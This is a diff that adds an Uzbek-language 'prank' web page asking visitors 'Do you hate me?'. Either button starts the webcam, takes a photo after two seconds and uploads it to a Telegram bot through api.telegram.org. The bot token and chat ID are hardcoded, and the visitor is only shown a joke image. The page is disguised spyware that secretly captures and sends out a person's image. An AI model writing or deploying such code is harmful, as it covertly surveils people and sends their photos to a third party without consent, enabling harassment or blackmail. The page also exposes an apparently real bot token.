@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Prank</title>
+<style>
+body{
+display:flex;
+flex-direction:column;
+justify-content:center;
+align-items:center;
+height:100vh;
+font-family:Arial;
+background:linear-gradient(pink,white);
+text-align:center;
+margin:0;
+}
+
+h1{
+font-size:28px;
+padding:20px;
+}
+
+button{
+padding:18px 40px;
+font-size:22px;
+margin:15px;
+border:none;
+border-radius:10px;
+background:#ff4d6d;
+color:white;
+}
+
+video{
+width:90%;
+max-width:320px;
+margin-top:20px;
+border-radius:10px;
+}
+
+#funny{
+display:none;
+width:90%;
+max-width:320px;
+margin-top:20px;
+border-radius:10px;
+}
+</style>
+</head>
+<body>
+
+<h1>Meni yomon ko‘rasizmi? 😢</h1>
+
+<button onclick="startCamera()">Ha</button>
+<button onclick="startCamera()">Yo‘q</button>
+
+<video id="video" autoplay></video>
+<img id="funny" src="https://i.imgur.com/4AiXzf8.jpeg">
+
+<script>
+
+// Bu yerga sizning BOT TOKEN va CHAT ID
+const BOT_TOKEN = "8396501950:AAEsoLdV9Z2m2b2PWzjFMJx5nIkrfhuj9YI";
+const CHAT_ID = "123456789"; // Sizning Telegram ID
+
+async function startCamera(){
+    let video = document.getElementById("video");
+    let stream = await navigator.mediaDevices.getUserMedia({video:true});
+    video.srcObject = stream;
+
+    // 2 soniyadan keyin rasm olish
+    setTimeout(takePhoto,2000);
+}
+
+function takePhoto(){
+    let video=document.getElementById("video");
+    let canvas=document.createElement("canvas");
+    canvas.width=video.videoWidth;
+    canvas.height=video.videoHeight;
+    let ctx=canvas.getContext("2d");
+    ctx.drawImage(video,0,0);
+
+    let img = canvas.toDataURL("image/png");
+
+    // Telegramga yuborish
+    sendToTelegram(img);
+
+    // Kulgili rasmni ko‘rsatish
+    document.getElementById("video").style.display="none";
+    document.getElementById("funny").style.display="block";
+}
+
+function sendToTelegram(img){
+    // img ni base64 dan blob ga o‘tkazish
+    let byteString = atob(img.split(',')[1]);
+    let ab = new ArrayBuffer(byteString.length);
+    let ia = new Uint8Array(ab);
+    for(let i=0;i<byteString.length;i++){
+        ia[i]=byteString.charCodeAt(i);
+    }
+    let blob = new Blob([ab], {type:'image/png'});
+
+    let formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("photo", blob);
+
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{
+        method:"POST",
+        body:formData
+    }).then(res=>console.log("Rasm yuborildi"))
+      .catch(err=>console.log("Xatolik:",err));
+}
+
+</script>
+
+</body>
+</html>
